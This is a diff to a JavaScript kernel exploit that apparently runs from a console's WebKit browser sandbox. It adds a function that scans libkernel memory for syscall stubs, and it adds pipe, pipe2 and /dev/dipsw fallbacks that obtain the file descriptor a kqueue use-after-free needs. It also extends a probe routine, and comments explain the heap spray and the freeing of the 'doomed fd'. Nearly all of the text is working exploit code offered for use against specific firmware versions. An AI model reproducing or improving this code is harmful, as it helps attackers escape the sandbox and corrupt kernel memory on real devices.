@@ -188,7 +188,7 @@ const TUNE = {
 /* any cdev will do: the exploit only needs a file whose operation table sits
    in kernel text. Deliberately not a socket -- the spray needs all 126 of
    those, and one short of that never lands in the right bucket. */
-const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
+const PROBE_NODES = ["/dev/dipsw", "/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
 /* The bootstrap carries its kernel addresses inside the machine code, so it
    is one blob per firmware. Between 13.52 and 14.00 exactly two of its ten
@@ -557,6 +557,28 @@ function stubFor(num) {
   return null;
 }
 
+/* Scan libkernel for a syscall stub by matching mov rax,<num> instruction
+   bytes: 49 xx xx xx xx c0 c7 48. Needed when the WebKit harness
+   pre-populated stubAddr doesn't include every syscall (pipe=42 is
+   commonly missing on 14.04). */
+function findStub(num) {
+  const cached = stubFor(num);
+  if (cached) return cached;
+  const c = host();
+  const base = c.libkernelBase;
+  if (!base) return null;
+  const limit = (c.off && c.off.k_scan_stage1) || 0x200000;
+  for (let o = 0; o < limit; o += 16) {
+    const q = c.p.read8(base.add32(o));
+    if ((q.low & 0x00ffffff) !== 0xc0c748 || (q.hi >>> 24) !== 0x49) continue;
+    const n = ((q.low >>> 24) | ((q.hi & 0x00ffffff) << 8)) >>> 0;
+    if (n !== num) continue;
+    STATE.stubs[num] = base.add32(o);
+    return STATE.stubs[num];
+  }
+  return null;
+}
+
 function sc(num) {
   const a = Array.prototype.slice.call(arguments, 1);
   const t = stubFor(num);
@@ -736,29 +758,52 @@ function shooter(gad) {
 
     /* Step 1: pipe() — create a fd pair. Try pipe(42) first, pipe2(542)
        as fallback. pipe() has no libkernel wrapper on some builds, so we
-       look up the stub by number and call it directly. */
+       scan libkernel for the stub with findStub(). */
     const pipeBuf = alloc(8);
     let pipeRv = -1;
     let pipeR = -1, pipeW = -1;
-    const p42 = stubFor(42);                              /* pipe */
+    let seedFd = -1;
+    let pipeWhy = "";
+    const p42 = findStub(42);                              /* pipe */
     if (p42) {
       pipeRv = host().callAddr(p42, [pipeBuf.at]).i32;
+      if (pipeRv < 0) {
+        pipeWhy = "pipe(42) rv=" + pipeRv + " errno=" + host().errno();
+        say("    [take] " + pipeWhy + "; trying pipe2(542) ...");
+      }
+    } else {
+      pipeWhy = "pipe(42) has no libkernel stub";
+      say("    [take] " + pipeWhy + "; trying pipe2(542) ...");
     }
     if (pipeRv < 0) {
-      const p542 = stubFor(S.pipe2);                      /* pipe2 */
+      const p542 = findStub(S.pipe2);                      /* pipe2 */
       if (p542) {
         pipeRv = host().callAddr(p542, [pipeBuf.at, 0]).i32;
+        if (pipeRv < 0) {
+          pipeWhy += "; pipe2(542) rv=" + pipeRv + " errno=" + host().errno();
+        }
+      } else {
+        pipeWhy += "; pipe2(542) has no libkernel stub either";
       }
     }
-    if (pipeRv < 0) {
-      this.why = "pipe() and pipe2() both failed, errno " + host().errno();
-      return null;
+    if (pipeRv >= 0) {
+      pipeR = pipeBuf.dv.getInt32(0, true);
+      pipeW = pipeBuf.dv.getInt32(4, true);
+      say("    [take] pipe read=" + pipeR + " write=" + pipeW);
+      this.devs.push(pipeR);
+      if (pipeW >= 0) this.devs.push(pipeW);
+      seedFd = pipeR;
+    } else {
+      /* Fallback: /dev/dipsw — always openable from browser sandbox */
+      const d = this.hold("/dev/dipsw");
+      if (d < 0) {
+        this.why = pipeWhy + "; dipsw fallback refused errno=" + host().errno();
+        return null;
+      }
+      pipeR = d;
+      seedFd = d;
+      say("    [take] pipe unavailable (" + pipeWhy + "); dipsw fallback fd=" + d);
     }
-    pipeR = pipeBuf.dv.getInt32(0, true);
-    pipeW = pipeBuf.dv.getInt32(4, true);
-    say("    [take] pipe read=" + pipeR + " write=" + pipeW);
-    this.devs.push(pipeR);
-    if (pipeW >= 0) this.devs.push(pipeW);
 
     /* Step 2: dup(pipeR) → doomed fd. The kqueue watches this fd; closing
        it (after all other references to the pipe are gone) is what frees
@@ -1867,11 +1912,30 @@ export function probeAfterglow(ctx) {
   out.probeNode = node;
   if (!node) no("no usable device node for the probe descriptor");
 
-  /* /dev/apm is a cloning node: each open makes a new numbered unit, and that
-     unit exists only while the descriptor is held. So they are not a resource
-     the sandbox hands out -- we make them. Held open on purpose here; closing
-     one is what frees its clone, and that is the free the exploit needs, not
-     something to do while counting. */
+  /* Test pipe()/pipe2() — the primary fd source for the UAF */
+  const testPipe = alloc(8);
+  let pipeOk = false;
+  let pipeSrc = "";
+  const tp42 = findStub(42);
+  if (tp42) {
+    const rv = host().callAddr(tp42, [testPipe.at]).i32;
+    if (rv >= 0) { pipeOk = true; pipeSrc = "pipe(42)"; sc(S.close, testPipe.dv.getInt32(0, true)); sc(S.close, testPipe.dv.getInt32(4, true)); }
+  }
+  if (!pipeOk) {
+    const tp542 = findStub(S.pipe2);
+    if (tp542) {
+      const rv = host().callAddr(tp542, [testPipe.at, 0]).i32;
+      if (rv >= 0) { pipeOk = true; pipeSrc = "pipe2(542)"; sc(S.close, testPipe.dv.getInt32(0, true)); sc(S.close, testPipe.dv.getInt32(4, true)); }
+    }
+  }
+  if (!pipeOk) {
+    const dfd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
+    if (dfd >= 0) { pipeOk = true; pipeSrc = "dipsw fallback"; sc(S.close, dfd); }
+  }
+  out.pipe = pipeOk ? (pipeSrc + " ok") : "all failed";
+  if (!pipeOk) no("pipe/pipe2/dipsw all refused -- no fd source for UAF");
+
+  /* /dev/apm test (informational -- may be blocked on 14.04) */
   const held = [];
   for (let i = 0; i < 20; i++) {
     const fd = sc(S.open, cstr("/dev/apm").at, 0).i32;
@@ -1879,7 +1943,6 @@ export function probeAfterglow(ctx) {
     held.push(fd);
   }
   out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
-  if (!held.length) no("/dev/apm cannot be opened in this sandbox");
 
   const open = [], refused = [];
   for (let u = 0; u < 32; u++) {
@@ -1947,6 +2010,7 @@ export function probeAfterglow(ctx) {
      single long line loses whichever number mattered */
   say("probe libc   " + out.libc);
   say("probe gadget " + out.gadgets + ", tail " + out.tail);
+  say("probe pipe   " + out.pipe);
   say("probe apm    " + out.apm + ", node " + out.probeNode);
   say("probe units  " + out.units + " open: " + out.unitList);
   say("probe refused " + out.unitRefused);
